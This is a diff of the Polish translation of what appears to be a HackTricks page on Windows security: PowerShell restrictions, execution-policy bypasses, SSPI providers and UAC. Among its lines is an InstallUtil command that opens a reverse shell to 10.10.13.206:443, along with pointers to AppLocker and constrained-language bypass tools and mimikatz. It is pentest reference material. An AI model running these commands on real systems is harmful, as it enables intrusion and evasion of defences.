 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /U c:\temp\psby.exe
 ```
 
-#### Reverse shell:
+#### <span class="translation-source-anchor" id="reverse-shell"></span>Powłoka zwrotna:
 
 ```bash
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /revshell=true /rhost=10.10.13.206 /rport=443 /U c:\temp\psby.exe
 ```
 
-Możesz użyć [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) lub [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick), aby **wykonywać** kod Powershell w dowolnym procesie i ominąć tryb ograniczony. Więcej informacji: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-constrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-constrained-language-mode).<sup>[[4]](#references)</sup>
+Możesz użyć [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) lub [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick), aby **wykonać kod PowerShell** w dowolnym procesie i ominąć tryb ograniczony. Więcej informacji: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[4]](#references)</sup>
 
-## Zasady wykonywania PS
+## <span class="translation-source-anchor" id="ps-execution-policy"></span>Zasady wykonywania PS
 
-Domyślnie ustawiona jest wartość **restricted.** Główne sposoby obejścia tej polityki:
+Domyślnie są ustawione na **restricted.** Główne sposoby obejścia tych zasad:
 
 ```bash
 1º Just copy and paste inside the interactive PS console
@@ -277,32 +277,34 @@ Powershell -command "Write-Host 'My voice is my passport, verify me.'"
 $command = "Write-Host 'My voice is my passport, verify me.'" $bytes = [System.Text.Encoding]::Unicode.GetBytes($command) $encodedCommand = [Convert]::ToBase64String($bytes) powershell.exe -EncodedCommand $encodedCommand
 ```
 
-Więcej informacji można znaleźć [tutaj](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)<sup>[[5]](#references)</sup>
+Więcej informacji znajdziesz [tutaj](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)<sup>[[5]](#references)</sup>
 
-## Security Support Provider Interface (SSPI)
+## <span class="translation-source-anchor" id="security-support-provider-interface-sspi"></span>Interfejs dostawcy obsługi zabezpieczeń (SSPI)
 
-To API, którego można używać do uwierzytelniania użytkowników.
+To interfejs API, którego można użyć do uwierzytelniania użytkowników.
 
-SSPI wybiera odpowiedni protokół uwierzytelniania dla dwóch komunikujących się maszyn, preferując Kerberos, jeśli jest dostępny. Protokoły te są implementowane przez Security Support Providers (SSP), instalowane w systemie Windows jako biblioteki DLL; obie strony muszą obsługiwać wynegocjowanego dostawcę.
+SSPI wybiera odpowiedni protokół uwierzytelniania dla dwóch komunikujących się komputerów, preferując Kerberos, gdy jest dostępny. Protokoły te są implementowane przez dostawców obsługi zabezpieczeń (SSP), instalowanych w systemie Windows jako biblioteki DLL; oba urządzenia muszą obsługiwać wynegocjowanego dostawcę.
 
-### Główne SSP
+### <span class="translation-source-anchor" id="main-ssps"></span>Główne SSP
 
 - **Kerberos**: preferowany
   - %windir%\Windows\System32\kerberos.dll
-- **NTLMv1** i **NTLMv2**: ze względu na kompatybilność
+- **NTLMv1** i **NTLMv2**: ze względu na zgodność
   - %windir%\Windows\System32\msv1_0.dll
 - **Digest**: serwery WWW i LDAP, hasło w postaci skrótu MD5
   - %windir%\Windows\System32\Wdigest.dll
 - **Schannel**: SSL i TLS
   - %windir%\Windows\System32\Schannel.dll
-- **Negotiate**: służy do negocjowania używanego protokołu (Kerberos lub NTLM; domyślnie wybierany jest Kerberos)
+- **Negotiate**: służy do negocjowania używanego protokołu (Kerberos lub NTLM; domyślnie Kerberos)
   - %windir%\Windows\System32\lsasrv.dll
 
-#### Negocjacja może obejmować kilka metod albo tylko jedną.
+#### <span class="translation-source-anchor" id="the-negotiation-could-offer-several-methods-or-only-one"></span>Negocjacja może oferować kilka metod albo tylko jedną.
 
-## UAC - Kontrola konta użytkownika
+<a id="uac"></a>
 
-[Kontrola konta użytkownika (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) to funkcja, która wyświetla **monit o zgodę na działania wymagające podwyższonych uprawnień**.
+## <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC — Kontrola konta użytkownika
+
+[Kontrola konta użytkownika (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) to funkcja, która umożliwia **wyświetlanie monitu o zgodę na działania wymagające podwyższonych uprawnień**.
 
 
 {{#ref}}
@@ -311,12 +313,12 @@ uac-user-account-control.md
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
-- [1] [Relaying dla gMSA – cube0x0 (Internet Archive)](https://web.archive.org/web/20200724233424/https://cube0x0.github.io/Relaying-for-gMSA/)
+- [1] [Przekazywanie uwierzytelniania dla gMSA – cube0x0 (Internet Archive)](https://web.archive.org/web/20200724233424/https://cube0x0.github.io/Relaying-for-gMSA/)
 - [2] [GMSAPasswordReader](https://github.com/rvazarkar/GMSAPasswordReader)
-- [3] [HTB Sendai – 0xdf: gMSA przez łańcuchowanie uprawnień do WinRM](https://0xdf.gitlab.io/2025/08/28/htb-sendai.html)
-- [4] [darthsidious – Bypassing AppLocker and PowerShell Constrained Language Mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)
-- [5] [NetSPI – 15 sposobów na ominięcie zasad wykonywania PowerShell](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)
-- [6] [howto ~ odszyfrowywanie plików EFS](https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files)
+- [3] [HTB Sendai – 0xdf: gMSA przez łańcuch uprawnień do WinRM](https://0xdf.gitlab.io/2025/08/28/htb-sendai.html)
+- [4] [darthsidious – omijanie AppLocker i trybu języka ograniczonego programu PowerShell](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)
+- [5] [NetSPI – 15 sposobów na ominięcie zasad wykonywania programu PowerShell](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)
+- [6] [poradnik ~ odszyfrowywanie plików EFS](https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files)
 - [7] [Microsoft - atrybut ms-DS-GroupMSAMembership](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
 
 {{#include ../../banners/hacktricks-training.md}}
